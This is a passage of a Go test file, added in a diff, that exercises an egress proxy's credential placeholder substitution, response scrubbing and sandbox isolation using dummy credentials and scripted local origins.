@@ -1,0 +1,1815 @@
+package main
+
+// Tests for org-secret substitution and response hygiene (egresssecrets.go,
+// plus the pumpHTTP/handleTLS wiring in egressproxy.go).
+//
+// ── What these have to prove ────────────────────────────────────────────────
+// The feature's whole boundary is "the credential goes out on requests we
+// choose, to hosts we choose, and never comes back in". So the interesting
+// tests are the negatives: the placeholder that must NOT be substituted, the
+// response that must NOT be delivered, the byte that must NOT reach a log.
+//
+// ── Why these run off-network ───────────────────────────────────────────────
+// Same seams as egressproxy_transform_test.go and egressproxy_1xx_test.go:
+// dialUpstreamFn / reoriginateTLSFn stand in for the real dialer, and the
+// credential store's one Linux-only dependency (the mlock'd arena) has its
+// allocator swapped for plain heap memory through secretMemAllocFn, which
+// secretlease.go exposes for exactly this. No root, no bridge, no Internet.
+
+import (
+	"bufio"
+	"bytes"
+	"crypto/tls"
+	"crypto/x509"
+	"fmt"
+	"io"
+	"log"
+	"net"
+	"net/http"
+	"net/netip"
+	"net/textproto"
+	"os"
+	"path/filepath"
+	"strings"
+	"sync"
+	"testing"
+	"time"
+
+	"github.com/kortix-ai/platinum/hosts/host-agent/internal/egresspolicy"
+)
+
+// ── fixtures ────────────────────────────────────────────────────────────────
+
+const (
+	secHostA      = "api.example.com"
+	secHostB      = "files.example.com"
+	secAuthHeader = "Authorization"
+	// secCred is the credential. Every assertion that it did NOT escape greps
+	// for this exact string, so it must not appear anywhere by accident.
+	secCred      = "sk_live_ZZ_CREDENTIAL_MUST_NOT_ESCAPE_ZZ"
+	secOtherCred = "sk_live_YY_SECOND_SANDBOX_CREDENTIAL_YY"
+)
+
+// secPlaceholder mints a deterministic, structurally valid placeholder: the
+// prefix plus 26 Crockford base32 characters. Deterministic so a failure
+// message is reproducible, and generated rather than hard-coded so the length
+// can never drift from placeholderLen.
+func secPlaceholder(tag string) string {
+	const alpha = "0123456789ABCDEFGHJKMNPQRSTVWXYZ"
+	b := make([]byte, placeholderBody)
+	h := 0
+	for i := 0; i < len(tag); i++ {
+		h = h*31 + int(tag[i])
+	}
+	for i := range b {
+		h = h*1103515245 + 12345
+		b[i] = alpha[(h>>16)&31]
+	}
+	return placeholderPrefix + string(b)
+}
+
+// secArena points the credential arena's allocator at ordinary heap memory.
+// secretMemAlloc refuses off Linux and needs CAP_IPC_LOCK on it; the seam
+// exists so the datapath can be tested without either.
+func secArena(t *testing.T) {
+	t.Helper()
+	arena.Lock()
+	prevAlloc := secretMemAllocFn
+	arena.mem, arena.ready, arena.tried, arena.err = nil, false, false, nil
+	arena.Unlock()
+	secretMemAllocFn = func(n int) ([]byte, error) { return make([]byte, n), nil }
+	if err := arenaInit(); err != nil {
+		t.Fatalf("arena init: %v", err)
+	}
+	t.Cleanup(func() {
+		arena.Lock()
+		arena.mem, arena.ready, arena.tried, arena.err = nil, false, false, nil
+		arena.Unlock()
+		secretMemAllocFn = prevAlloc
+	})
+}
+
+// secHealthy satisfies the parts of the six-condition health gate that are not
+// about the lease itself: the anti-spoof rules being installed AND enforcing
+// (condition 6 — proxyLookup(srcIP) is the proxy's only tenant identification)
+// and the proxy listener being bound.
+func secHealthy(t *testing.T) {
+	t.Helper()
+	// l2iso.ParseMode("") is ModeAudit, so an unset PT_L2_ISOLATION means
+	// "counters only" — indistinguishable from no anti-spoof rules at all as
+	// far as a forged source address is concerned, and therefore not healthy
+	// enough to hold a credential. Set it explicitly rather than let the
+	// ambient environment decide what these tests are exercising.
+	t.Setenv("PT_L2_ISOLATION", "enforce")
+	l2Mu.Lock()
+	prevAntispoof := antispoofInstalled
+	antispoofInstalled = true
+	l2Mu.Unlock()
+
+	proxyStartMu.Lock()
+	prevLn := proxyLn
+	if proxyLn == nil {
+		ln, err := net.Listen("tcp", "127.0.0.1:0")
+		if err != nil {
+			proxyStartMu.Unlock()
+			t.Fatalf("stand-in listener: %v", err)
+		}
+		proxyLn = ln
+	}
+	proxyStartMu.Unlock()
+
+	t.Cleanup(func() {
+		l2Mu.Lock()
+		antispoofInstalled = prevAntispoof
+		l2Mu.Unlock()
+		proxyStartMu.Lock()
+		if proxyLn != prevLn && proxyLn != nil {
+			_ = proxyLn.Close()
+		}
+		proxyLn = prevLn
+		proxyStartMu.Unlock()
+	})
+}
+
+// secPolicy builds the shape the control plane emits for an armed sandbox: a
+// domain allow-list, a default deny, and one transform rule per allow-listed
+// host whose header value carries the PLACEHOLDER (never the credential — that
+// is what keeps Policy.Fingerprint() free of secrets).
+func secPolicy(t *testing.T, rules []egresspolicy.Rule, domains []string, allowCIDRs []string) *egresspolicy.Policy {
+	t.Helper()
+	pol, err := egresspolicy.Parse(egresspolicy.Wire{
+		V: 2, Proxy: true,
+		Domains: domains,
+		Deny:    []string{egresspolicy.AllTraffic},
+		Allow:   allowCIDRs,
+		Rules:   rules,
+	})
+	if err != nil {
+		t.Fatalf("parse policy: %v", err)
+	}
+	return pol
+}
+
+// secEntry registers a proxy entry (policy + a real per-sandbox CA) for a
+// sandbox and returns it, undoing the registration at test end.
+func secEntry(t *testing.T, sandboxID, ip string, pol *egresspolicy.Policy) *proxyEntry {
+	t.Helper()
+	ca, err := loadOrCreateSandboxCA(sandboxID, t.TempDir())
+	if err != nil {
+		t.Fatalf("sandbox CA: %v", err)
+	}
+	proxyRegister(ip, "pt-test-"+sandboxID, sandboxID, pol, ca)
+	t.Cleanup(func() {
+		proxyUnregister(ip)
+		forgetSandboxCA(sandboxID)
+	})
+	return proxyLookup(ip)
+}
+
+// secArm installs a lease directly into the store, which is what the lease
+// path would have done after opening a sealed bundle. Bypassing the sealing
+// layer on purpose: these tests are about the datapath.
+func secArm(t *testing.T, sandboxID string, views []SecretBindingView, values []string) {
+	t.Helper()
+	if len(views) != len(values) {
+		t.Fatalf("secArm: %d views but %d values", len(views), len(values))
+	}
+	bindings := make([]secretBinding, 0, len(views))
+	for i, v := range views {
+		ref, err := arenaPutValue([]byte(values[i]))
+		if err != nil {
+			t.Fatalf("arena put: %v", err)
+		}
+		bindings = append(bindings, secretBinding{view: v, ref: ref})
+	}
+	secretStore.Lock()
+	secretStore.leases[sandboxID] = &secretLease{
+		sandboxID: sandboxID,
+		epoch:     1,
+		bindings:  bindings,
+		issuedAt:  time.Now(),
+		expiry:    time.Now().Add(time.Hour),
+		ttl:       time.Hour,
+	}
+	secretStore.Unlock()
+	t.Cleanup(func() { zeroizeSandbox(sandboxID, "test cleanup") })
+}
+
+// secView is the ordinary binding shape: one host, one header, redact-on-echo.
+// Header names are given LOWERCASED, exactly as secretlease.go stores them, so
+// the canonicalization on the way into the substitution table is exercised.
+func secView(placeholder string, allow []string, headers []string) SecretBindingView {
+	return SecretBindingView{
+		BindingID: "sbnd_test", Placeholder: placeholder, SecretID: "sec_test", Gen: 1,
+		Allow: allow, Headers: headers, OnEcho: "redact",
+	}
+}
+
+// ── unit: the placeholder ───────────────────────────────────────────────────
+
+func TestIsPlaceholder(t *testing.T) {
+	good := secPlaceholder("a")
+	if len(good) != 36 {
+		t.Fatalf("fixture placeholder is %d bytes, want 36", len(good))
+	}
+	tests := []struct {
+		name string
+		in   string
+		want bool
+	}{
+		{"well formed", good, true},
+		{"one byte short", good[:35], false},
+		{"one byte long", good + "0", false},
+		{"lowercase body is NOT normalized", placeholderPrefix + strings.ToLower(good[len(placeholderPrefix):]), false},
+		{"wrong prefix case", "PT_SECRET_" + good[len(placeholderPrefix):], false},
+		{"Crockford excludes I", placeholderPrefix + "I" + good[len(placeholderPrefix)+1:], false},
+		{"Crockford excludes L", placeholderPrefix + "L" + good[len(placeholderPrefix)+1:], false},
+		{"Crockford excludes O", placeholderPrefix + "O" + good[len(placeholderPrefix)+1:], false},
+		{"Crockford excludes U", placeholderPrefix + "U" + good[len(placeholderPrefix)+1:], false},
+		{"empty", "", false},
+		{"prefix only", placeholderPrefix, false},
+	}
+	for _, tc := range tests {
+		t.Run(tc.name, func(t *testing.T) {
+			if got := isPlaceholder(tc.in); got != tc.want {
+				t.Fatalf("isPlaceholder(%q) = %v, want %v", tc.in, got, tc.want)
+			}
+		})
+	}
+}
+
+// ── unit: the substitution pass ─────────────────────────────────────────────
+
+// TestSubstitutePassDoesNotChain is the property the single left-to-right pass
+// exists for. A credential whose bytes LITERALLY ARE another live placeholder
+// must be emitted as opaque output: a second pass over the output would spend
+// sandbox B's credential on sandbox A's request, and a rescan loop is also
+// quadratic on input an attacker picks.
+func TestSubstitutePassDoesNotChain(t *testing.T) {
+	phA, phB := secPlaceholder("chain-a"), secPlaceholder("chain-b")
+	// A's credential IS B's placeholder, verbatim.
+	table := map[string]string{phA: phB, phB: secCred}
+
+	calls := 0
+	out, hits := substitutePass("Bearer "+phA, func(ph string) ([]byte, bool) {
+		calls++
+		v, ok := table[ph]
+		return []byte(v), ok
+	})
+
+	if hits != 1 {
+		t.Fatalf("hits = %d, want 1 — exactly one substitution should have happened", hits)
+	}
+	if out != "Bearer "+phB {
+		t.Fatalf("out = %q, want %q — the substituted value must be emitted verbatim, not rescanned", out, "Bearer "+phB)
+	}
+	if strings.Contains(out, secCred) {
+		t.Fatalf("out contains B's credential — the pass rescanned its own output")
+	}
+	if calls != 1 {
+		t.Fatalf("resolve was called %d times, want 1 — output must never be re-examined", calls)
+	}
+}
+
+// TestSubstitutePassOccurrenceCap pins the ≤1-per-binding-per-request bound.
+// An earlier draft allowed 64; 64 × 4096 is a 256 KiB length amplifier that is
+// measurable end to end from inside the sandbox.
+func TestSubstitutePassOccurrenceCap(t *testing.T) {
+	ph := secPlaceholder("cap")
+	used := 0
+	in := ph + " " + ph + " " + ph
+	out, hits := substitutePass(in, func(string) ([]byte, bool) {
+		if used >= occurrencesPerBinding {
+			return nil, false
+		}
+		used++
+		return []byte(secCred), true
+	})
+	if hits != occurrencesPerBinding {
+		t.Fatalf("hits = %d, want %d", hits, occurrencesPerBinding)
+	}
+	want := secCred + " " + ph + " " + ph
+	if out != want {
+		t.Fatalf("out = %q, want %q — occurrences past the cap must be forwarded verbatim", out, want)
+	}
+}
+
+// TestSubstitutePassLeavesNonPlaceholdersAlone covers the shapes that look
+// like a placeholder from a distance. A near miss must cost one byte of
+// advance, not a substitution.
+func TestSubstitutePassLeavesNonPlaceholdersAlone(t *testing.T) {
+	ph := secPlaceholder("alone")
+	for _, in := range []string{
+		"",
+		"Bearer nothing-here",
+		placeholderPrefix,                                   // prefix with no body
+		placeholderPrefix + strings.Repeat("I", 26),         // body outside the alphabet
+		strings.ToLower(ph),                                 // case matters
+		placeholderPrefix + ph[len(placeholderPrefix):][:25], // one byte short
+	} {
+		out, hits := substitutePass(in, func(string) ([]byte, bool) {
+			t.Fatalf("resolve called for %q — nothing in it is a placeholder", in)
+			return nil, false
+		})
+		if hits != 0 || out != in {
+			t.Fatalf("substitutePass(%q) = (%q, %d), want the input unchanged", in, out, hits)
+		}
+	}
+}
+
+// ── unit: the response scrubber ─────────────────────────────────────────────
+
+// chunkReader hands out one pre-arranged chunk per Read, so a test can decide
+// exactly where a value straddles a read boundary.
+type chunkReader struct{ chunks [][]byte }
+
+func (r *chunkReader) Read(p []byte) (int, error) {
+	for len(r.chunks) > 0 && len(r.chunks[0]) == 0 {
+		r.chunks = r.chunks[1:]
+	}
+	if len(r.chunks) == 0 {
+		return 0, io.EOF
+	}
+	n := copy(p, r.chunks[0])
+	r.chunks[0] = r.chunks[0][n:]
+	return n, nil
+}
+
+func (r *chunkReader) Close() error { return nil }
+
+func secScrubber(values ...string) *armedSet {
+	set := &armedSet{sandboxID: "sbx_scrub", byPlaceholder: map[string]*armedBinding{}}
+	for _, v := range values {
+		set.values = append(set.values, []byte(v))
+		if len(v) > set.maxLen {
+			set.maxLen = len(v)
+		}
+	}
+	return set
+}
+
+func secReadAll(t *testing.T, set *armedSet, chunks ...[]byte) string {
+	t.Helper()
+	b, err := io.ReadAll(set.scrubBody(&chunkReader{chunks: chunks}))
+	if err != nil {
+		t.Fatalf("read scrubbed body: %v", err)
+	}
+	return string(b)
+}
+
+// TestScrubSplitAcrossEveryBoundary is the core scrubber test: the credential
+// is delivered split at EVERY one of its len-1 interior boundaries, with
+// enough filler on each side that the split lands on a real sweep boundary
+// (the scrubber fills to at least scrubMinFill before it sweeps).
+//
+// A scrubber with any data-dependent carry passes some of these and fails
+// others, which is exactly why the loop covers all of them.
+func TestScrubSplitAcrossEveryBoundary(t *testing.T) {
+	filler := bytes.Repeat([]byte("f"), 5000)
+	set := secScrubber(secCred)
+	for k := 1; k < len(secCred); k++ {
+		head := append(append([]byte(nil), filler...), secCred[:k]...)
+		tail := append([]byte(secCred[k:]), filler...)
+		got := secReadAll(t, set, head, tail)
+		if strings.Contains(got, secCred) {
+			t.Fatalf("split at %d: the credential survived the scrubber", k)
+		}
+		if n := strings.Count(got, scrubToken); n != 1 {
+			t.Fatalf("split at %d: %d redaction tokens, want 1 (output %q…)", k, n, got[:min(len(got), 80)])
+		}
+		if want := len(filler)*2 + len(scrubToken); len(got) != want {
+			t.Fatalf("split at %d: output is %d bytes, want %d", k, len(got), want)
+		}
+	}
+}
+
+// TestScrubSplitAtMaxValueLength runs the same split test with a credential of
+// exactly maxSecretValueLen. That is the case the constant carry is sized for:
+// a longer value could start before the release boundary and end after it, and
+// the scrubber would emit its first half.
+func TestScrubSplitAtMaxValueLength(t *testing.T) {
+	long := strings.Repeat("A", maxSecretValueLen-4) + "TAIL"
+	if len(long) != maxSecretValueLen {
+		t.Fatalf("fixture is %d bytes, want %d", len(long), maxSecretValueLen)
+	}
+	filler := bytes.Repeat([]byte("f"), 6000)
+	set := secScrubber(long)
+	// Every boundary would be 4095 subtests of 16 KiB each; the ones that can
+	// possibly fail are at the extremes and around the carry, so walk those
+	// densely and stride the middle.
+	for _, k := range []int{1, 2, 3, 4094, 4095, len(long) - 2, len(long) - 1} {
+		if k < 1 || k >= len(long) {
+			continue
+		}
+		head := append(append([]byte(nil), filler...), long[:k]...)
+		tail := append([]byte(long[k:]), filler...)
+		if got := secReadAll(t, set, head, tail); strings.Contains(got, long) {
+			t.Fatalf("split at %d: a %d-byte credential survived the scrubber", k, len(long))
+		}
+	}
+	for k := 5; k < len(long)-2; k += 137 {
+		head := append(append([]byte(nil), filler...), long[:k]...)
+		tail := append([]byte(long[k:]), filler...)
+		if got := secReadAll(t, set, head, tail); strings.Contains(got, long) {
+			t.Fatalf("split at %d: a %d-byte credential survived the scrubber", k, len(long))
+		}
+	}
+}
+
+// TestScrubSplitAcrossThreeReads delivers the credential in three pieces.
+//
+// Note what this can and cannot show. scrubMinFill == maxSecretValueLen, so a
+// value can straddle at most TWO sweeps by construction; three source reads
+// are coalesced by io.ReadAtLeast into one or two sweeps. That is a property
+// worth having a test hold still, not a gap.
+func TestScrubSplitAcrossThreeReads(t *testing.T) {
+	filler := bytes.Repeat([]byte("f"), 5000)
+	set := secScrubber(secCred)
+	for i := 1; i < len(secCred)-1; i++ {
+		for _, j := range []int{i + 1, len(secCred) - 1} {
+			if j <= i || j >= len(secCred) {
+				continue
+			}
+			got := secReadAll(t, set,
+				append(append([]byte(nil), filler...), secCred[:i]...),
+				[]byte(secCred[i:j]),
+				append([]byte(secCred[j:]), filler...),
+			)
+			if strings.Contains(got, secCred) {
+				t.Fatalf("split at (%d,%d): the credential survived the scrubber", i, j)
+			}
+			if n := strings.Count(got, scrubToken); n != 1 {
+				t.Fatalf("split at (%d,%d): %d redaction tokens, want 1", i, j, n)
+			}
+		}
+	}
+}
+
+// TestScrubCarryIsConstant is the anti-oracle test. The number of bytes held
+// back must not depend on the armed value's length: the guest terminated TLS
+// against a certificate this proxy minted, so it reads the raw chunk sizes,
+// and a carry of max(len(value))-1 publishes that length on every response.
+func TestScrubCarryIsConstant(t *testing.T) {
+	const produced = 5000
+	body := bytes.Repeat([]byte("x"), produced)
+
+	released := func(valueLen int) int {
+		set := secScrubber(strings.Repeat("V", valueLen))
+		// A source that yields the body and then blocks forever: whatever comes
+		// out of the first Read is what the scrubber was willing to release.
+		src := &blockingAfter{data: append([]byte(nil), body...)}
+		r := set.scrubBody(src)
+		buf := make([]byte, produced)
+		n, err := r.Read(buf)
+		if err != nil {
+			t.Fatalf("value length %d: read: %v", valueLen, err)
+		}
+		return n
+	}
+
+	want := produced - scrubCarry
+	for _, vl := range []int{1, 8, 64, 1024, maxSecretValueLen} {
+		if got := released(vl); got != want {
+			t.Fatalf("a %d-byte value released %d of %d bytes, want %d — the carry is data-dependent and leaks the value's length",
+				vl, got, produced, want)
+		}
+	}
+}
+
+// blockingAfter yields data once and then blocks, standing in for an origin
+// that has stopped talking without closing the connection.
+type blockingAfter struct {
+	data []byte
+	done chan struct{}
+	once sync.Once
+}
+
+func (b *blockingAfter) Read(p []byte) (int, error) {
+	if len(b.data) > 0 {
+		n := copy(p, b.data)
+		b.data = b.data[n:]
+		return n, nil
+	}
+	b.once.Do(func() { b.done = make(chan struct{}) })
+	<-b.done
+	return 0, io.EOF
+}
+
+func (b *blockingAfter) Close() error {
+	b.once.Do(func() { b.done = make(chan struct{}) })
+	close(b.done)
+	return nil
+}
+
+// TestScrubManyOccurrences proves the sweep is linear in the number of hits
+// rather than quadratic. The count is chosen by the ORIGIN, so a
+// find-earliest-then-restart loop is a host CPU denial of service reachable
+// from any allow-listed host.
+func TestScrubManyOccurrences(t *testing.T) {
+	const n = 20000
+	body := bytes.Repeat([]byte(secCred+"|"), n)
+	set := secScrubber(secCred)
+	done := make(chan string, 1)
+	go func() { done <- secReadAll(t, set, body) }()
+	select {
+	case got := <-done:
+		if strings.Contains(got, secCred) {
+			t.Fatalf("a credential survived a %d-occurrence body", n)
+		}
+		if c := strings.Count(got, scrubToken); c != n {
+			t.Fatalf("%d redaction tokens, want %d", c, n)
+		}
+	case <-time.After(30 * time.Second):
+		t.Fatalf("scrubbing %d occurrences took over 30s — the sweep is quadratic in the hit count", n)
+	}
+}
+
+func min(a, b int) int {
+	if a < b {
+		return a
+	}
+	return b
+}
+
+// ── unit: arm-time policy compatibility ─────────────────────────────────────
+
+// TestSecretsPolicySupportsArming is the BLOCKING check from the design.
+// Forcing Policy.Proxy=true was never enough to terminate TLS: handleTLS
+// splices on `len(RuleFor(sni)) == 0`, which is PER-SNI, while NeedsCA() —
+// what decides whether a CA exists at all — is `len(p.Rules) > 0`, a GLOBAL
+// property. Each case below is a policy under which a credential would have
+// gone out spliced, unsubstituted and unscrubbed, with no error anywhere.
+func TestSecretsPolicySupportsArming(t *testing.T) {
+	secArena(t)
+	ph := secPlaceholder("armcheck")
+	goodRule := egresspolicy.Rule{Host: secHostA, Headers: map[string]string{secAuthHeader: "Bearer " + ph}}
+	view := secView(ph, []string{secHostA}, []string{"authorization"})
+
+	tests := []struct {
+		name    string
+		wire    egresspolicy.Wire
+		view    SecretBindingView
+		noCA    bool
+		wantErr string
+	}{
+		{
+			name: "well formed",
+			wire: egresspolicy.Wire{V: 2, Proxy: true, Domains: []string{secHostA}, Deny: []string{egresspolicy.AllTraffic}, Rules: []egresspolicy.Rule{goodRule}},
+			view: view,
+		},
+		{
+			name:    "no certificate authority",
+			wire:    egresspolicy.Wire{V: 2, Proxy: true, Domains: []string{secHostA}, Deny: []string{egresspolicy.AllTraffic}, Rules: []egresspolicy.Rule{goodRule}},
+			view:    view,
+			noCA:    true,
+			wantErr: "certificate authority",
+		},
+		{
+			name:    "no default deny",
+			wire:    egresspolicy.Wire{V: 2, Proxy: true, Rules: []egresspolicy.Rule{goodRule}},
+			view:    view,
+			wantErr: "domain allow-list",
+		},
+		{
+			name: "allow-listed host has no transform rule",
+			wire: egresspolicy.Wire{V: 2, Proxy: true, Domains: []string{secHostA, secHostB}, Deny: []string{egresspolicy.AllTraffic},
+				Rules: []egresspolicy.Rule{goodRule}},
+			view:    secView(ph, []string{secHostA, secHostB}, []string{"authorization"}),
+			wantErr: "no transform rule",
+		},
+		{
+			name: "host is not on the sandbox domain list at all",
+			wire: egresspolicy.Wire{V: 2, Proxy: true, Domains: []string{secHostA}, Deny: []string{egresspolicy.AllTraffic},
+				Rules: []egresspolicy.Rule{goodRule}},
+			view:    secView(ph, []string{secHostB}, []string{"authorization"}),
+			wantErr: "not on the sandbox's domain allow-list",
+		},
+		{
+			name: "the transform rule carries a DIFFERENT placeholder",
+			wire: egresspolicy.Wire{V: 2, Proxy: true, Domains: []string{secHostA}, Deny: []string{egresspolicy.AllTraffic},
+				Rules: []egresspolicy.Rule{{Host: secHostA, Headers: map[string]string{secAuthHeader: "Bearer " + secPlaceholder("other")}}}},
+			view:    view,
+			wantErr: "no transform header carries",
+		},
+		{
+			name: "the placeholder is in a header the binding did not name",
+			wire: egresspolicy.Wire{V: 2, Proxy: true, Domains: []string{secHostA}, Deny: []string{egresspolicy.AllTraffic},
+				Rules: []egresspolicy.Rule{{Host: secHostA, Headers: map[string]string{"X-Api-Key": ph}}}},
+			view:    view,
+			wantErr: "no transform header carries",
+		},
+		{
+			name: "wildcard allow entry",
+			wire: egresspolicy.Wire{V: 2, Proxy: true, Domains: []string{"*." + secHostA}, Deny: []string{egresspolicy.AllTraffic},
+				Rules: []egresspolicy.Rule{{Host: "*." + secHostA, Headers: map[string]string{secAuthHeader: "Bearer " + ph}}}},
+			view:    secView(ph, []string{"*." + secHostA}, []string{"authorization"}),
+			wantErr: "wildcards are not accepted",
+		},
+	}
+
+	for _, tc := range tests {
+		t.Run(tc.name, func(t *testing.T) {
+			pol, err := egresspolicy.Parse(tc.wire)
+			if err != nil {
+				t.Fatalf("parse policy: %v", err)
+			}
+			ent := &proxyEntry{sandboxID: "sbx_armcheck", policy: pol}
+			if !tc.noCA {
+				ca, err := loadOrCreateSandboxCA("sbx_armcheck_"+tc.name, t.TempDir())
+				if err != nil {
+					t.Fatalf("CA: %v", err)
+				}
+				ent.ca = ca
+			}
+			err = secretsPolicySupportsArming([]SecretBindingView{tc.view}, ent)
+			if tc.wantErr == "" {
+				if err != nil {
+					t.Fatalf("secretsPolicySupportsArming = %v, want nil", err)
+				}
+				return
+			}
+			if err == nil {
+				t.Fatalf("secretsPolicySupportsArming = nil, want an error mentioning %q", tc.wantErr)
+			}
+			if !strings.Contains(err.Error(), tc.wantErr) {
+				t.Fatalf("error = %q, want it to mention %q", err, tc.wantErr)
+			}
+		})
+	}
+}
+
+// ── the armed pumpHTTP rig ──────────────────────────────────────────────────
+
+// armedRig drives pumpHTTP the way handleTLS does for a terminated :443
+// connection: pinnedHost is the SNI, port is 443, and the transform rule for
+// that SNI has already been resolved.
+type armedRig struct {
+	guest  net.Conn
+	br     *bufio.Reader
+	done   chan struct{}
+	origin *secOrigin
+	// dialed records every (verdict, host) pumpHTTP asked the dialer for.
+	dialMu sync.Mutex
+	dialed []string
+}
+
+func (r *armedRig) dials() []string {
+	r.dialMu.Lock()
+	defer r.dialMu.Unlock()
+	return append([]string(nil), r.dialed...)
+}
+
+func startArmedRig(t *testing.T, ent *proxyEntry, sni string, origin *secOrigin, verdict egresspolicy.Verdict) *armedRig {
+	t.Helper()
+	rig := &armedRig{done: make(chan struct{}), origin: origin}
+
+	prevDial := dialUpstreamFn
+	dialUpstreamFn = func(v egresspolicy.Verdict, host string, _ netip.AddrPort, _ int) (net.Conn, error) {
+		rig.dialMu.Lock()
+		rig.dialed = append(rig.dialed, fmt.Sprintf("%d|%s", v, host))
+		rig.dialMu.Unlock()
+		return net.Dial("tcp", origin.addr)
+	}
+	prevReorig := reoriginateTLSFn
+	// The upstream is a plaintext scripted origin; the re-origination step is
+	// what a real :443 upstream would add and is not what these tests are
+	// about, so it is a pass-through here.
+	reoriginateTLSFn = func(nc net.Conn, _ string) (net.Conn, error) { return nc, nil }
+	t.Cleanup(func() { dialUpstreamFn, reoriginateTLSFn = prevDial, prevReorig })
+
+	guestSide, proxySide := net.Pipe()
+	dst := netip.AddrPortFrom(netip.MustParseAddr("203.0.113.10"), 443)
+	rig.guest, rig.br = guestSide, bufio.NewReader(guestSide)
+	headers := ent.policy.RuleFor(sni)
+	go func() {
+		defer close(rig.done)
+		pumpHTTP(proxySide, ent, verdict, sni, dst, 443, headers)
+	}()
+	_ = guestSide.SetDeadline(time.Now().Add(20 * time.Second))
+	t.Cleanup(func() {
+		_ = guestSide.Close()
+		select {
+		case <-rig.done:
+		case <-time.After(5 * time.Second):
+			t.Errorf("pumpHTTP did not return after the guest connection closed")
+		}
+	})
+	return rig
+}
+
+func (r *armedRig) send(t *testing.T, method, path, host string, hdr http.Header) *http.Request {
+	t.Helper()
+	req, err := http.NewRequest(method, path, nil)
+	if err != nil {
+		t.Fatalf("build request: %v", err)
+	}
+	req.Host = host
+	for k, vs := range hdr {
+		for _, v := range vs {
+			req.Header.Add(k, v)
+		}
+	}
+	if err := req.Write(r.guest); err != nil {
+		t.Fatalf("write request: %v", err)
+	}
+	return req
+}
+
+func (r *armedRig) read(t *testing.T, req *http.Request) *http.Response {
+	t.Helper()
+	resp, err := http.ReadResponse(r.br, req)
+	if err != nil {
+		t.Fatalf("read response: %v", err)
+	}
+	return resp
+}
+
+// echoOrigin answers every request with a 200 whose headers report what it
+// received, so a test can see the request as the ORIGIN saw it rather than
+// only as the proxy claimed to have sent it.
+func echoOrigin(t *testing.T, extra func(req *http.Request) string, body string) *secOrigin {
+	t.Helper()
+	return newSecOrigin(t, func(_ int, req *http.Request, _ *bufio.Reader, c net.Conn) bool {
+		head := "HTTP/1.1 200 OK\r\n" +
+			"X-Saw-Auth: " + strings.ReplaceAll(req.Header.Get(secAuthHeader), "\r\n", "") + "\r\n" +
+			"X-Saw-Accept-Encoding: " + req.Header.Get("Accept-Encoding") + "\r\n" +
+			"X-Saw-Conditional: " + fmt.Sprintf("inm=%q im=%q ir=%q range=%q", req.Header.Get("If-None-Match"),
+			req.Header.Get("If-Match"), req.Header.Get("If-Range"), req.Header.Get("Range")) + "\r\n" +
+			"X-Saw-Upgrade: " + fmt.Sprintf("up=%q conn=%q expect=%q", req.Header.Get("Upgrade"),
+			req.Header.Get("Connection"), req.Header.Get("Expect")) + "\r\n"
+		if extra != nil {
+			head += extra(req)
+		}
+		head += fmt.Sprintf("Content-Length: %d\r\n\r\n", len(body))
+		_, _ = io.WriteString(c, head+body)
+		return true
+	})
+}
+
+// secArmedSandbox is the whole standard fixture: healthy host, arena, a policy
+// with a transform rule carrying the placeholder, a registered proxy entry and
+// an armed lease.
+func secArmedSandbox(t *testing.T, sandboxID, ip string, views []SecretBindingView, values []string, extraDomains []string, allowCIDRs []string) *proxyEntry {
+	t.Helper()
+	secArena(t)
+	secHealthy(t)
+	var rules []egresspolicy.Rule
+	domains := append([]string(nil), extraDomains...)
+	seen := map[string]bool{}
+	for _, v := range views {
+		for _, h := range v.Allow {
+			if seen[h] {
+				continue
+			}
+			seen[h] = true
+			domains = append(domains, h)
+			rules = append(rules, egresspolicy.Rule{
+				Host: h, Headers: map[string]string{secAuthHeader: "Bearer " + v.Placeholder},
+			})
+		}
+	}
+	pol := secPolicy(t, rules, domains, allowCIDRs)
+	ent := secEntry(t, sandboxID, ip, pol)
+	secArm(t, sandboxID, views, values)
+	return ent
+}
+
+// ── substitution, end to end ────────────────────────────────────────────────
+
+// TestArmedSubstitutionReachesTheOrigin is the happy path: the transform rule
+// puts the placeholder in Authorization, and the ORIGIN sees the credential.
+// Asserted at the origin, not at the proxy's return value — that is the
+// difference between "a branch was taken" and "these bytes were on a socket".
+func TestArmedSubstitutionReachesTheOrigin(t *testing.T) {
+	ph := secPlaceholder("happy")
+	ent := secArmedSandbox(t, "sbx_happy", "10.42.7.1",
+		[]SecretBindingView{secView(ph, []string{secHostA}, []string{"authorization"})},
+		[]string{secCred}, nil, nil)
+
+	origin := echoOrigin(t, nil, "ok")
+	rig := startArmedRig(t, ent, secHostA, origin, egresspolicy.VerdictAllowByDomain)
+
+	req := rig.send(t, http.MethodGet, "/v1/charges", secHostA, nil)
+	resp := rig.read(t, req)
+	if resp.StatusCode != http.StatusOK {
+		t.Fatalf("status = %d, want 200", resp.StatusCode)
+	}
+	if got := resp.Header.Get("X-Saw-Auth"); got != "" {
+		// The origin echoed the credential back in a header; the scrubber must
+		// have removed it before the guest ever saw the response.
+		if strings.Contains(got, secCred) {
+			t.Fatalf("the guest was shown the credential in X-Saw-Auth: %q", got)
+		}
+	}
+	// What the origin actually received.
+	if got := origin.lastAuth(); got != "Bearer "+secCred {
+		t.Fatalf("origin saw Authorization = %q, want %q", got, "Bearer "+secCred)
+	}
+	_ = readBody(t, resp)
+}
+
+// TestCrossSandboxPlaceholderReplayForwardsUnchanged is the reason the
+// substitution table is keyed (sandboxID, placeholder) and never placeholder
+// alone. A placeholder is a bearer capability for ITS sandbox; two sandboxes
+// share this host and this process.
+func TestCrossSandboxPlaceholderReplayForwardsUnchanged(t *testing.T) {
+	phA := secPlaceholder("victim")
+	phB := secPlaceholder("attacker")
+
+	// Sandbox A: the victim, armed with the credential the attacker wants.
+	secArmedSandbox(t, "sbx_victim", "10.42.7.2",
+		[]SecretBindingView{secView(phA, []string{secHostA}, []string{"authorization"})},
+		[]string{secCred}, nil, nil)
+
+	// Sandbox B: the attacker. Armed with its OWN credential for the same host,
+	// so it legitimately terminates and substitutes — and its binding names a
+	// SECOND header (x-replay) that the transform rule does not set, which is
+	// the strongest position the attacker can reach under transform-only.
+	secArena(t)
+	secHealthy(t)
+	polB := secPolicy(t, []egresspolicy.Rule{
+		{Host: secHostA, Headers: map[string]string{secAuthHeader: "Bearer " + phB}},
+	}, []string{secHostA}, nil)
+	entB := secEntry(t, "sbx_attacker", "10.42.7.3", polB)
+	secArm(t, "sbx_attacker",
+		[]SecretBindingView{secView(phB, []string{secHostA}, []string{"authorization", "x-replay"})},
+		[]string{secOtherCred})
+
+	origin := echoOrigin(t, nil, "ok")
